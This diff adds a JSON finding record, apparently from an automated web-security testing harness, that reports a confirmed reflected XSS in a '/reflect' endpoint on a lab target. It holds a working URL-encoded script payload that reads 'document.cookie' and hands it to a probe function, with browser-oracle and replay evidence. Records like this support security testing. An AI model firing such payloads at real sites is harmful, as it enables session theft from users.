@@ -1,0 +1,41 @@
+{
+  "id": "20261214-063740-2560-005",
+  "class": "xss",
+  "title": "Reflected XSS in /reflect endpoint",
+  "severity": "high",
+  "cwe": "CWE-79",
+  "location": {},
+  "poc": {
+    "requests": [
+      {
+        "method": "GET",
+        "url": "/reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E"
+      }
+    ],
+    "victim": {
+      "method": "GET",
+      "url": "/reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E"
+    },
+    "expect": [
+      "canary_observed"
+    ]
+  },
+  "confirmation": {
+    "verdict": "confirmed",
+    "evidence": [
+      {
+        "kind": "browser",
+        "description": "the probe fired from the target origin http://zt-target:8080 with the zt_canary cookie in its payload; visited as victim \"victim\" (logged in by the oracle; session verified by GET /inbox); the request below is the GET the browser sent (the agent's method, body and headers are never sent)",
+        "request": {
+          "method": "GET",
+          "url": "http://zt-target:8080/reflect?q=%3Cscript%3Etry%7Bwindow.__zt_xss_probe(String(document.cookie))%7Dcatch(e)%7B%7D%3C%2Fscript%3E"
+        }
+      },
+      {
+        "kind": "replay",
+        "description": "reproduced on a freshly reset and re-seeded target, confirmed by the browser oracle"
+      }
+    ]
+  },
+  "specialist": "xss"
+}
